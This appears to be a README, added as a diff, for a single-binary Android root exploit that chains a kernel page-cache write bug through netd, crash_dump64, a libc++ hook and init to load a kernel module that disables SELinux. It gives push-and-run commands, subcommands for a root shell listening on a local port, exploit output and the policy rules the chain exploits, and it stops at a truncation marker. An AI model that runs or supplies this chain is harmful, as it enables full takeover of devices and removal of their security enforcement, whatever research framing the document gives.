@@ -1,0 +1,114 @@
+DirtyWrap -> netd -> init -> vendor_modprobe -> LKM
+
+Android security research: a single-file, self-contained root chain for Android 16 (kernel 6.6.144-android15-8, OnePlus CPH2653), built on DirtyWrap (CVE-2026-145930).
+
+中文简介：一个把 DirtyWrap（CVE-2026-145930）页缓存写原语、netd 域 root shell、crash_dump64 域桥、libc++ hook、init tid=1 触发、vendor_modprobe 加载内核模块（关 SELinux + KernelSU）串起来的单文件研究工具。仅用于安全研究，限自有/授权设备。
+
+目标设备要求： 目标设备须为运行未修补 DirtyWrap（CVE-2026-145930）内核且已加载 tls（kTLS）模块的 aarch64 Android 机型，同时具备 adb shell 权限、未关闭系统日志缓冲，且内核处于匹配的 GKI KMI、未强制校验模块签名（CONFIG_MODULE_SIG_FORCE 关闭）并保留 AOSP 默认的 crash_dump 与 init → vendor_modprobe SELinux 策略链路。
+
+Research only. This tool sets SELinux to Permissive and loads a third-party kernel module while running. Do not use it on a daily driver or on devices you do not own. All changes are in-memory (page cache) and vanish on reboot, but the LKM + permissive SELinux window is a real security risk. Use at your own risk.
+
+What is this?
+
+A single static aarch64 binary (files/dw_netd_root_full, ~13 MB) that takes an Android device from adb shell (uid 2000, u:r:shell:s0, SELinux Enforcing) to a full root shell in one command:
+
+/data/local/tmp/dw_netd_root_full full
+
+It combines two independent research efforts into one chain:
+
+| Stage | What happens |
+|---|---|
+| Stage 0 - netd root shell | DirtyWrap (kTLS sk_msg_clone() cursor-wrap) overwrites the page cache of /system/bin/iptables (entry offset parsed at runtime from the ELF header) with a 1028-byte payload. Toggling wifi / airplane-mode makes netd re-fork+exec /system/bin/iptables-restore; the new process runs in u:r:netd:s0, uid 0 and opens a persistent root shell on 127.0.0.1:45678 (it answers netd's #PING keep-alive and drops supplementary groups). |
+| Stage 1 - full root | The DWRoot chain (DirtyWrap port of DFRoot): overwrite crash_dump64 with a splicehelper to get a crash_dump-domain bridge for vendor_file -> write dfroot.ko into a vendor .so -> hook std::ostream::sentry in libc++.so -> double-fork an orphan so init tid=1 reaps it and hits the hook -> shellcode sets /proc/self/attr/exec = u:r:vendor_modprobe:s0 and execs insmod -> dfroot.ko sets selinux_state = false (SELinux permissive) and runs bootstrap -> ksud late-load (KernelSU/SukiSU, optional). |
+| Result | SELinux is Permissive; full drops you into a root shell re-labelled to u:r:su:s0 with uid=0 gid=0 groups=0. |
+
+Why "netd then init"? The netd shell is the reliable, persistent uid-0 foothold; the init/vendor_modprobe path is what actually lets a module be loaded and SELinux be switched off. The final shell is u:r:su:s0 because a permissive SELinux lets /proc/self/attr/exec apply on exec.
+
+Tested on
+
+| Item | Value |
+|---|---|
+| Device | OnePlus CPH2653 (OP5D55L1), Android 16 / SDK 36 |
+| Kernel | 6.6.144-android15-8-g93e223c276e7-abogki500782043-4k (KMI android15-6.6) |
+| Build | CPH2653_16.0.7.201(EX01) |
+| State before | getenforce -> Enforcing, adb shell uid=2000 u:r:shell:s0 |
+| State after | getenforce -> Permissive, root shell uid=0(root) gid=0(root) groups=0(root) context=u:r:su:s0 |
+
+Other KMI builds (android12-5.10 ... android17-6.18) are compiled and embedded, but only android15-6.6 has been tested on real hardware. Testers with other devices/KMIs are very welcome (see "Cross-device" below).
+
+Requirements
+
+- Kernel in the DirtyWrap range (v4.20 .. before 6.6.165 / 6.7 etc.) with tls loaded (ktls). On the tested device tls is already in /proc/modules.
+- adb shell access (uid 2000 is enough; no root needed to start).
+- For the full chain: SELinux policy must allow crash_dump_exec exec (domain-wide on AOSP), init -> vendor_modprobe transition, and vendor_modprobe sys_module (all present on stock Android 16 / GKI).
+- Developer option "Log buffer size" must not be Off (persist.log.tag=S short-circuits LOG(INFO) and the libc++ sentry hook would never fire).
+- No KernelSU / su required. If KernelSU is absent the ksud late-load step is skipped and the chain still ends with SELinux permissive + full root shell.
+
+Quick start
+
+adb push files/dw_netd_root_full /data/local/tmp/dw_netd_root_full
+adb shell
+chmod 755 /data/local/tmp/dw_netd_root_full
+/data/local/tmp/dw_netd_root_full full
+
+full runs stage 0 + stage 1 and then drops you into the root shell (prompt :/ # ). Type exit to leave.
+
+Other subcommands:
+
+/data/local/tmp/dw_netd_root_full setup            # stage 0 only: netd-domain root shell on 127.0.0.1:45678
+/data/local/tmp/dw_netd_root_full shell "id"       # run a command in the netd-domain root shell
+/data/local/tmp/dw_netd_root_full shell            # interactive netd-domain root shell
+/data/local/tmp/dw_netd_root_full restore          # restore the iptables snapshot saved by setup + kill the 45678 payload
+
+Recovery: reboot the device. Page-cache patches, the LKM and SELinux state all reset.
+
+Do not run setenforce 1 inside the u:r:su:s0 root shell. The su domain has no allow rules in the policy; switching back to Enforcing kills the shell immediately. Reboot to restore Enforcing instead.
+
+Verified output (clean Enforcing state after reboot)
+
+[*] target resolved: /system/bin/iptables entry file offset 0x28000
+[*] writing embedded payload (1028 bytes) to /system/bin/iptables @ 0x28000
+payload=1028 changed=948
+[*] triggering netd to re-exec iptables-restore...
+[+] netd root shell is up on 127.0.0.1:45678
+[*] detected KMI: android15-6.6
+[+] stage files written to /data/local/tmp/dwroot (bootstrap=2166576 ksud=8704240)
+[*] running stage 1 (DWRoot chain)...
+ setup ===
+found ko_target: /vendor/lib64/libstagefright_aidl_bufferpool2.so
+run tag: 10311
+kTLS attached (DirtyWrap primitive ready)
+
+ exploit (patching files) ===
+patch: crash_dump64  one-shot lock → clone grandchild
+                    → /proc/self/attr/exec = u:r:vendor_modprobe:s0
+                    → execve("/vendor/bin/insmod", [insmod, vendor .so])
+      LKM           selinux_state = false
+                    (+ patches oplus_exe_block_ret_handler / oplus_root_check_post_handler / defex if present)
+                    → call_usermodehelper → /data/local/tmp/dwroot/bootstrap
+      bootstrap     ksud late-load --kmi android15-6.6 --allow-shell --package-name com.sukisu.nova
+                    (skipped gracefully if ksud/KernelSU is absent)
+      Result        SELinux Permissive → 45678 shell re-labelled to u:r:su:s0
+
+Key SELinux facts used (AOSP / stock Android 16)
+
+| Fact | Policy / kernel basis |
+|---|---|
+| Any domain can exec crash_dump64 and transition to crash_dump | typetransition domain crash_dump_exec process crash_dump + allow domain crash_dump_exec (file (read getattr map execute open)) |
+| crash_dump can read vendor_file | allow crash_dump vendor_file (file (ioctl read getattr lock map open watch watch_reads)) |
+| Any domain can read system_lib_file / system_file | allow domain system_lib_file (file (read getattr map execute open)) |
+| init → vendor_modprobe transition | allow init vendor_modprobe (process (transition)) |
+| vendor_modprobe can load modules from vendor_file | allow vendor_modprobe self (capability (sys_module)) + allow vendor_modprobe vendor_file (system (module_load)) |
+| init can set its exec context | allow init self (process (setexec ...)) |
+| Writing selinux_state works | CONFIG_SECURITY_SELINUX_DEVELOP=y + CONFIG_RANDSTRUCT_NONE=y (enforcing is the first field) |
+| Same-KMI cross-minor-version module load | same_magic() skips the version string when the module has CRCs; dfroot.ko has an empty __versions so no symbol CRC check |
+
+Cross-device reuse
+
+The single binary was designed to be reusable in two dimensions:
+
+1. Same KMI family (different device / OTA, same androidN-M.m)
+
+- iptables entry offset is parsed at runtime: reads the ELF header e_entry and the matching PT_LOAD segment, so an OTA that moves the entry no longer breaks the tool. Candidates tried in order: /system/bin/iptables, /system/bin/ip6tables, /system/bin/iptables-restore.
+
+…（内容已截断）
